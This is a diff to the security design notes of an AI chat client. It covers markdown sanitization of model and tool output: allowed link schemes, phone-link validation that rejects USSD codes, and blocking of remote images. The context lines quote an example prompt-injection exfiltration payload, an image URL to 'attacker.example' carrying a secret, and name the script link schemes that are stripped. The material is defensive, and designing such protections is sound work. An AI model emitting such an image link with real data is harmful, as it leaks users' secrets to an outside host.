@@ -120,8 +120,9 @@ action_hash:  sha256:8c4f...  (recomputed on-device from rendered args, echoed o
 Every string returned by an LLM or tool is treated as untrusted input:
 
 - **Markdown sanitization:** Zero raw HTML pass-through (`rehype-raw` forbidden). Only `https:`,
-  `http:`, and `mailto:` links are linkified; `javascript:`, `data:`, and `vbscript:` links are
-  stripped. Links show their destination host before opening.
+  `http:`, `mailto:`, `tel:`, and `sms:` links are linkified (`tel:` and `sms:` strictly validate
+  phone numbers and reject USSD/MMI `*`/`#` codes); `javascript:`, `data:`, and `vbscript:` links
+  are stripped. Links show their destination host, address, or phone number before opening.
 - **No remote images:** Markdown images load only from the backend's own artifacts. An image URL is
   the classic prompt-injection exfiltration channel (`![](https://attacker.example/?q=<secret>)`
   leaks on render, with no click), so the client renders remote image references as inert links and
